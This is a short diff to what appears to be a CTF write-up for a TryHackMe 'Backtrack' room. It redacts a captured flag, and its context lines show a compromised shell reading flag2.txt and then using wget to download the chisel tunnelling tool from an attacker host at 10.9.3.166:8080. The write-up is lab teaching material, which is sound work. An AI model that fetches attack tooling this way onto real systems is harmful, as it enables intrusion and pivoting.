@@ -33,7 +33,7 @@ ls
 flag2.txt  web_snapshot.zip
 orville@Backtrack:/home/orville$ cat flag2, .txt
 cat flag2.txt
-THM{01d8e83d0ea776345fa9bf4bc08c249d}
+THM{REDACTED}
 orville@Backtrack:/home/orville$ wget http://10.9.3.166:8080? /chisel
 wget http://10.9.3.166:8080/chisel
 --2025-01-16 12:11:15--  http://10.9.3.166:8080/chisel
